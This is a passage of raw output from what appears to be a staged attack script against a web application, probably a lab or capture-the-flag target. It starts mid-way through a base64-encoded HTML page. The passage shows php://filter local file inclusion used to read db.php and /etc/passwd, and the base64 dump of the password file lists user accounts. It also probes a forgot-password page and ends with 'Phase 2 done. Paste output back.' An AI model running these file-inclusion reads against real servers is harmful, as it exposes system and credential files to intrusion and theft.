z0iZmllbGQiPg0KCQkJCTxsYWJlbCBmb3I9Im1lc3NhZ2UiPk1lc3NhZ2UgRGV0YWlsczwvbGFiZWw+DQoJCQkJPHRleHRhcmVhIG5hbWU9Im1lc3NhZ2UiIGlkPSJtZXNzYWdlIiByb3dzPSI0IiBwbGFjZWhvbGRlcj0iVGVsbCB1cyB3aGF0IHlvdSdkIGxpa2UgdG8gZm9jdXMgb24uLi4iIHJlcXVpcmVkPjwvdGV4dGFyZWE+DQoJCQk8L2Rpdj4NCgkJPC9kaXY+DQoNCgkJPHVsIGNsYXNzPSJhY3Rpb25zIHNwZWNpYWwiIHN0eWxlPSJtYXJnaW4tdG9wOiAyZW07Ij4NCgkJCTxsaT48YnV0dG9uIHR5cGU9InN1Ym1pdCIgY2xhc3M9ImJ1dHRvbiBwcmltYXJ5Ij5SZXNlcnZlIE1lZXRpbmc8L2J1dHRvbj48L2xpPg0KCQk8L3VsPg0KCTwvZm9ybT4NCjwvc2VjdGlvbj4NCg0KCQkJCQk8L2Rpdj4NCg0KCQkJCTwhLS0gRm9vdGVyIC0tPg0KCQkJCQk8Zm9vdGVyIGlkPSJmb290ZXIiPg0KCQkJCQkJPHNlY3Rpb24+DQoJCQkJCQkJPGgyPkNvbnRhY3QgSW5mbzwvaDI+DQoJCQkJCQkJPGRsIGNsYXNzPSJhbHQiPg0KCQkJCQkJCQk8ZHQ+QWRkcmVzczwvZHQ+DQoJCQkJCQkJCTxkZD4xMjM0IFNvbWV3aGVyZSBSb2FkICZidWxsOyBOYXNodmlsbGUsIFROIDAwMDAwICZidWxsOyBVU0E8L2RkPg0KCQkJCQkJCQk8ZHQ+UGhvbmU8L2R0Pg0KCQkJCQkJCQk8ZGQ+KDAwMCkgMDAwLTAwMDAgeCAwMDAwPC9kZD4NCgkJCQkJCQkJPGR0PkVtYWlsPC9kdD4NCgkJCQkJCQkJPGRkPjxhIGhyZWY9IiMiPmluZm9ybWF0aW9uQHVudGl0bGVkLnRsZDwvYT48L2RkPg0KCQkJCQkJCTwvZGw+DQoJCQkJCQkJPHVsIGNsYXNzPSJpY29ucyI+DQoJCQkJCQkJCTxsaT48YSBocmVmPSIjIiBjbGFzcz0iaWNvbiBicmFuZHMgZmEtdHdpdHRlciBhbHQiPjxzcGFuIGNsYXNzPSJsYWJlbCI+VHdpdHRlcjwvc3Bhbj48L2E+PC9saT4NCgkJCQkJCQkJPGxpPjxhIGhyZWY9IiMiIGNsYXNzPSJpY29uIGJyYW5kcyBmYS1mYWNlYm9vay1mIGFsdCI+PHNwYW4gY2xhc3M9ImxhYmVsIj5GYWNlYm9vazwvc3Bhbj48L2E+PC9saT4NCgkJCQkJCQkJPGxpPjxhIGhyZWY9IiMiIGNsYXNzPSJpY29uIGJyYW5kcyBmYS1pbnN0YWdyYW0gYWx0Ij48c3BhbiBjbGFzcz0ibGFiZWwiPkluc3RhZ3JhbTwvc3Bhbj48L2E+PC9saT4NCgkJCQkJCQkJPGxpPjxhIGhyZWY9IiMiIGNsYXNzPSJpY29uIGJyYW5kcyBmYS1naXRodWIgYWx0Ij48c3BhbiBjbGFzcz0ibGFiZWwiPkdpdEh1Yjwvc3Bhbj48L2E+PC9saT4NCgkJCQkJCQkJPGxpPjxhIGhyZWY9IiMiIGNsYXNzPSJpY29uIGJyYW5kcyBmYS1kcmliYmJsZSBhbHQiPjxzcGFuIGNsYXNzPSJsYWJlbCI+RHJpYmJibGU8L3NwYW4+PC9hPjwvbGk+DQoJCQkJCQkJPC91bD4NCgkJCQkJCTwvc2VjdGlvbj4NCgkJCQkJCTxwIGNsYXNzPSJjb3B5cmlnaHQiPiZjb3B5OyBVbnRpdGxlZC4gRGVzaWduOiA8YSBocmVmPSJodHRwczovL2h0bWw1dXAubmV0Ij5IVE1MNSBVUDwvYT4uPC9wPg0KCQkJCQk8L2Zvb3Rlcj4NCg0KCQkJPC9kaXY+DQoNCgkJPCEtLSBTY3JpcHRzIC0tPg0KCQkJPHNjcmlwdCBzcmM9ImFzc2V0cy9qcy9qcXVlcnkubWluLmpzIj48L3NjcmlwdD4NCgkJCTxzY3JpcHQgc3JjPSJhc3NldHMvanMvanF1ZXJ5LnNjcm9sbGV4Lm1pbi5qcyI+PC9zY3JpcHQ+DQoJCQk8c2NyaXB0IHNyYz0iYXNzZXRzL2pzL2pxdWVyeS5zY3JvbGx5Lm1pbi5qcyI+PC9zY3JpcHQ+DQoJCQk8c2NyaXB0IHNyYz0iYXNzZXRzL2pzL2Jyb3dzZXIubWluLmpzIj48L3NjcmlwdD4NCgkJCTxzY3JpcHQgc3JjPSJhc3NldHMvanMvYnJlYWtwb2ludHMubWluLmpzIj48L3NjcmlwdD4NCgkJCTxzY3JpcHQgc3JjPSJhc3NldHMvanMvdXRpbC5qcyI+PC9zY3JpcHQ+DQoJCQk8c2NyaXB0IHNyYz0iYXNzZXRzL2pzL21haW4uanMiPjwvc2NyaXB0Pg0KDQoJPC9ib2R5Pg0KPC9odG1sPg== </pre>
+
+
+
+[*] PHP filter ? base64 encode db.php
+<pre> </pre>
+
+
+
+[*] PHP filter ? /etc/passwd via absolute path
+<pre>cm9vdDp4OjA6MDpyb290Oi9yb290Oi9iaW4vYmFzaApkYWVtb246eDoxOjE6ZGFlbW9uOi91c3Ivc2JpbjovdXNyL3NiaW4vbm9sb2dpbgpiaW46eDoyOjI6YmluOi9iaW46L3Vzci9zYmluL25vbG9naW4Kc3lzOng6MzozOnN5czovZGV2Oi91c3Ivc2Jpbi9ub2xvZ2luCnN5bmM6eDo0OjY1NTM0OnN5bmM6L2JpbjovYmluL3N5bmMKZ2FtZXM6eDo1OjYwOmdhbWVzOi91c3IvZ2FtZXM6L3Vzci9zYmluL25vbG9naW4KbWFuOng6NjoxMjptYW46L3Zhci9jYWNoZS9tYW46L3Vzci9zYmluL25vbG9naW4KbHA6eDo3Ojc6bHA6L3Zhci9zcG9vbC9scGQ6L3Vzci9zYmluL25vbG9naW4KbWFpbDp4Ojg6ODptYWlsOi92YXIvbWFpbDovdXNyL3NiaW4vbm9sb2dpbgpuZXdzOng6OTo5Om5ld3M6L3Zhci9zcG9vbC9uZXdzOi91c3Ivc2Jpbi9ub2xvZ2luCnV1Y3A6eDoxMDoxMDp1dWNwOi92YXIvc3Bvb2wvdXVjcDovdXNyL3NiaW4vbm9sb2dpbgpwcm94eTp4OjEzOjEzOnByb3h5Oi9iaW46L3Vzci9zYmluL25vbG9naW4Kd3d3LWRhdGE6eDozMzozMzp3d3ctZGF0YTovdmFyL3d3dzovdXNyL3NiaW4vbm9sb2dpbgpiYWNrdXA6eDozNDozNDpiYWNrdXA6L3Zhci9iYWNrdXBzOi91c3Ivc2Jpbi9ub2xvZ2luCmxpc3Q6eDozODozODpNYWlsaW5nIExpc3QgTWFuYWdlcjovdmFyL2xpc3Q6L3Vzci9zYmluL25vbG9naW4KaXJjOng6Mzk6Mzk6aXJjZDovcnVuL2lyY2Q6L3Vzci9zYmluL25vbG9naW4KX2FwdDp4OjQyOjY1NTM0Ojovbm9uZXhpc3RlbnQ6L3Vzci9zYmluL25vbG9naW4Kbm9ib2R5Ong6NjU1MzQ6NjU1MzQ6bm9ib2R5Oi9ub25leGlzdGVudDovdXNyL3NiaW4vbm9sb2dpbgpzeXN0ZW1kLW5ldHdvcms6eDo5OTg6OTk4OnN5c3RlbWQgTmV0d29yayBNYW5hZ2VtZW50Oi86L3Vzci9zYmluL25vbG9naW4Kc3lzdGVtZC10aW1lc3luYzp4Ojk5Nzo5OTc6c3lzdGVtZCBUaW1lIFN5bmNocm9uaXphdGlvbjovOi91c3Ivc2Jpbi9ub2xvZ2luCmRoY3BjZDp4OjEwMDo2NTUzNDpESENQIENsaWVudCBEYWVtb24sLCw6L3Vzci9saWIvZGhjcGNkOi9iaW4vZmFsc2UKbWVzc2FnZWJ1czp4OjEwMToxMDI6Oi9ub25leGlzdGVudDovdXNyL3NiaW4vbm9sb2dpbgpzeXN0ZW1kLXJlc29sdmU6eDo5OTI6OTkyOnN5c3RlbWQgUmVzb2x2ZXI6LzovdXNyL3NiaW4vbm9sb2dpbgpwb2xsaW5hdGU6eDoxMDI6MTo6L3Zhci9jYWNoZS9wb2xsaW5hdGU6L2Jpbi9mYWxzZQpwb2xraXRkOng6OTkxOjk5MTpVc2VyIGZvciBwb2xraXRkOi86L3Vzci9zYmluL25vbG9naW4Kc3lzbG9nOng6MTAzOjEwNDo6L25vbmV4aXN0ZW50Oi91c3Ivc2Jpbi9ub2xvZ2luCnV1aWRkOng6MTA0OjEwNTo6L3J1bi91dWlkZDovdXNyL3NiaW4vbm9sb2dpbgp0Y3BkdW1wOng6MTA1OjEwNzo6L25vbmV4aXN0ZW50Oi91c3Ivc2Jpbi9ub2xvZ2luCnRzczp4OjEwNjoxMDg6VFBNIHNvZnR3YXJlIHN0YWNrLCwsOi92YXIvbGliL3RwbTovYmluL2ZhbHNlCmxhbmRzY2FwZTp4OjEwNzoxMDk6Oi92YXIvbGliL2xhbmRzY2FwZTovdXNyL3NiaW4vbm9sb2dpbgpmd3VwZC1yZWZyZXNoOng6OTg5Ojk4OTpGaXJtd2FyZSB1cGRhdGUgZGFlbW9uOi92YXIvbGliL2Z3dXBkOi91c3Ivc2Jpbi9ub2xvZ2luCnVzYm11eDp4OjEwODo0Njp1c2JtdXggZGFlbW9uLCwsOi92YXIvbGliL3VzYm11eDovdXNyL3NiaW4vbm9sb2dpbgpzc2hkOng6MTA5OjY1NTM0OjovcnVuL3NzaGQ6L3Vzci9zYmluL25vbG9naW4KbXlzcWw6eDoxMTA6MTEwOk15U1FMIFNlcnZlciwsLDovbm9uZXhpc3RlbnQ6L2Jpbi9mYWxzZQpjYWRkeTp4Ojk5OTo5ODg6Q2FkZHkgd2ViIHNlcnZlcjovdmFyL2xpYi9jYWRkeTovdXNyL3NiaW4vbm9sb2dpbgpqYW1lczp4OjEwMDE6MTAwMTo6L2hvbWUvamFtZXM6L2Jpbi9zaAphdXRoOng6MTAwMjoxMDAyOjovaG9tZS9hdXRoOi9iaW4vc2gKYXZhOng6MTAwMzoxMDAzOjovaG9tZS9hdmE6L2Jpbi9zaAp1YnVudHU6eDoxMDA0OjEwMDQ6VWJ1bnR1Oi9ob21lL3VidW50dTovYmluL2Jhc2gK </pre>
+
+
+
+==========================================
+[*] Also check /forgot-password on 5000
+==========================================
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Forgot Password - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Forgot Password</h2>
+        <p>Please contact your system administrator to reset your password.</p>
+        <a href="/login" class="btn">Back to Login</a>
+    </div>
+</body>
+</html>
+[*] Phase 2 done. Paste output back.
